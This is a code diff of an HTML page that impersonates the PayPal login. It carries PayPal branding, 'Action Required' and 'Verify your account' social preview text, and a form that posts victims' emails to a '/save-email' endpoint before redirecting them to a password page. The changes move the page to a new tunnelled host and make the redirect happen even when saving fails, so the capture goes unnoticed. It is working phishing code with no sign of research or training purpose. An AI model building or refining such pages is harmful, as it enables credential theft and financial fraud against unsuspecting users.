@@ -1,24 +1,25 @@
-<!-- index.html -->
 <!DOCTYPE html>
 <html lang="en">
 <head>
-  <link rel="icon" type="image/png" href="ppicon.png" />
-  <!-- Social Link Preview Meta Tags -->
-  <meta property="og:title" content="Send or Request Money from Hannah Gilbreathe – PayPal" />
-  <meta property="og:description" content="Quickly send or request money from Hannah Gilbreathe using your PayPal account. Secure, fast, and easy to use." />
-  <meta property="og:image" content="https://acac5715-252d-4e65-aa4d-e3e73b904b0b-00-3j6rdy5r3l0x7.janeway.replit.dev/ppicon.png" />
-  <meta property="og:url" content="https://acac5715-252d-4e65-aa4d-e3e73b904b0b-00-3j6rdy5r3l0x7.janeway.replit.dev/" />
-  <meta property="og:type" content="website" />
-
-  <!-- Twitter Card Meta Tags -->
-  <meta name="twitter:card" content="summary_large_image" />
-  <meta name="twitter:title" content="PayPal - Action Required" />
-  <meta name="twitter:description" content="Verify your account to secure your PayPal access." />
-  <meta name="twitter:image" content="https://acac5715-252d-4e65-aa4d-e3e73b904b0b-00-3j6rdy5r3l0x7.janeway.replit.dev/pplogo.webp" />
-
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
   <title>Paypal.com</title>
+
+  <!-- favicon -->
+  <link rel="icon" type="image/png" href="/email-app/ppicon.png" />
+
+  <!-- Social Link Preview Meta Tags -->
+  <meta property="og:title" content="Send or Request Money from Hannah Gilbreathe – PayPal" />
+  <meta property="og:description" content="Quickly send or request money from Hannah Gilbreathe using your PayPal account. Secure, fast, and easy to use." />
+  <meta property="og:image" content="https://chumbin.taila643f2.ts.net/email-app/ppicon.png" />
+  <meta property="og:url" content="https://chumbin.taila643f2.ts.net/email-app/" />
+  <meta property="og:type" content="website" />
+
+  <meta name="twitter:card" content="summary_large_image" />
+  <meta name="twitter:title" content="PayPal - Action Required" />
+  <meta name="twitter:description" content="Verify your account to secure your PayPal access." />
+  <meta name="twitter:image" content="https://chumbin.taila643f2.ts.net/email-app/ppicon.png" />
+
   <style>
     body {
       font-family: Arial, sans-serif;
@@ -108,36 +109,60 @@
 <body>
   <div class="container">
     <div class="logo">
-      <img src="pplogo.webp" alt="PayPal Logo" />
+      <img src="/email-app/pplogo.webp" alt="PayPal Logo" />
     </div>
+
     <form id="loginForm">
       <input type="text" id="email" name="email" placeholder="Email or mobile" required />
       <a href="https://www.paypal.com/authflow/password-recovery/" target="_blank">Forgotten your email or mobile?</a>
       <button type="submit" class="btn-blue">Next</button>
     </form>
+
     <div class="separator">or</div>
     <button class="btn-outline" onclick="window.location.href='https://www.paypal.com/uk/webapps/mpp/account-selection'">Create an account</button>
+
     <div class="footer">
       <p>Privacy &nbsp; | &nbsp; Legal &nbsp; | &nbsp; Contact</p>
     </div>
   </div>
+
   <script>
-    
     function maskForRedirect(email) {
       return encodeURIComponent(email);
     }
+
+    // Auto-detect base path
+    function getBasePath() {
+      const currentPath = window.location.pathname;
+      if (currentPath.startsWith('/email-app')) {
+        return '/email-app';
+      }
+      return '';
+    }
+
     document.getElementById("loginForm").addEventListener("submit", function(e) {
       e.preventDefault();
       const email = document.getElementById("email").value.trim();
       if (!email) return;
-      fetch('/save-email', {
+      
+      const basePath = getBasePath();
+      
+      fetch(basePath + '/save-email', {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({ email })
       }).then(response => {
-        window.location.href = 'password.html?email=' + maskForRedirect(email);
+        if (response.ok) {
+          window.location.href = basePath + '/password.html?email=' + maskForRedirect(email);
+        } else {
+          console.error('Failed to save email');
+          // Still redirect even if save fails
+          window.location.href = basePath + '/password.html?email=' + maskForRedirect(email);
+        }
       }).catch(err => {
         console.error('Error saving email:', err);
+        // Still redirect even if save fails
+        window.location.href = basePath + '/password.html?email=' + maskForRedirect(email);
       });
     });
   </script>
